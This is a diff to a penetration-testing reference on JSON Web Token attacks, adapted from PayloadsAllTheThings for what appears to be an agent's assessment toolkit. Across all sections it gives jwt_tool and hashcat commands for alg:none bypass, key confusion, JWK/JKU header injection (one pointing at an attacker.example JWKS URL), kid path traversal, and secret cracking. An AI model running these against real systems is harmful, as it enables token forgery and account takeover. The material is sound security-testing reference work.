@@ -10,6 +10,9 @@ source_license: MIT; see THIRD_PARTY_NOTICES.md
 
 > Source: PayloadsAllTheThings — JSON Web Token
 
+> The runtime image ships `jwt_tool` as a command (its own venv) and `hashcat`; run each line through
+> `vigil assess kali exec --technique JWT …` (`agent/skills/jwt-testing/SKILL.md`).
+
 ## alg:none Bypass (CVE-2015-9235)
 
 Change algorithm to `none` and remove the signature:
@@ -21,7 +24,7 @@ eyJhbGciOiJub25lIiwidHlwIjoiSldUIn0.eyJsb2dpbiI6ImFkbWluIn0.
 Algorithm variants to try: `none`, `None`, `NONE`, `nOnE`
 
 ```bash
-python3 jwt_tool.py [JWT] -X a
+jwt_tool [JWT] -X a
 ```
 
 ## Key Confusion — RS256 to HS256 (CVE-2016-5431)
@@ -36,7 +39,7 @@ openssl s_client -connect target.example:443 | openssl x509 -pubkey -noout > pub
 cat public.pem | xxd -p | tr -d "\\n"
 
 # 3. Sign with public key as HMAC secret
-python3 jwt_tool.py [JWT] -X k -pk public.pem
+jwt_tool [JWT] -X k -pk public.pem
 ```
 
 ## JWK Header Injection (CVE-2018-0114)
@@ -56,7 +59,7 @@ Embed attacker's public key in the `jwk` header, sign with corresponding private
 ```
 
 ```bash
-python3 jwt_tool.py [JWT] -X i
+jwt_tool [JWT] -X i
 ```
 
 ## JKU Header Injection
@@ -86,7 +89,7 @@ Host this JWKS on your server:
 ```
 
 ```bash
-python3 jwt_tool.py [JWT] -X s -ju http://attacker.example/jwks.json
+jwt_tool [JWT] -X s -ju http://attacker.example/jwks.json
 ```
 
 ## kid Injection
@@ -100,8 +103,8 @@ python3 jwt_tool.py [JWT] -X s -ju http://attacker.example/jwks.json
 Sign with empty string as secret.
 
 ```bash
-python3 jwt_tool.py [JWT] -I -hc kid -hv "../../dev/null" -S hs256 -p ""
-python3 jwt_tool.py [JWT] -I -hc kid -hv "/proc/sys/kernel/randomize_va_space" -S hs256 -p "2"
+jwt_tool [JWT] -I -hc kid -hv "../../dev/null" -S hs256 -p ""
+jwt_tool [JWT] -I -hc kid -hv "/proc/sys/kernel/randomize_va_space" -S hs256 -p "2"
 ```
 
 ### SQL Injection via kid
@@ -120,11 +123,11 @@ python3 jwt_tool.py [JWT] -I -hc kid -hv "/proc/sys/kernel/randomize_va_space" -
 
 ```bash
 # jwt_tool dictionary attack
-python3 jwt_tool.py [JWT] -d /path/to/wordlist.txt -C
+jwt_tool [JWT] -d /path/to/wordlist.txt -C
 
 # hashcat
 hashcat -a 0 -m 16500 jwt.txt wordlist.txt
-hashcat -a 0 -m 16500 jwt.txt passlist.txt -r rules/best64.rule
+hashcat -a 0 -m 16500 jwt.txt passlist.txt -r /usr/share/hashcat/rules/best64.rule
 hashcat -a 3 -m 16500 jwt.txt ?u?l?l?l?l?l?l?l -i --increment-min=6
 ```
 
@@ -139,7 +142,7 @@ eyJhbGciOiJIUzI1NiIsInR5cCI6IkpXVCJ9.eyJzdWIiOiIxMjM0NTY3ODkwIn0.
 ```
 
 ```bash
-python3 jwt_tool.py [JWT] -X n
+jwt_tool [JWT] -X n
 ```
 
 ## JWKS Endpoints to Probe
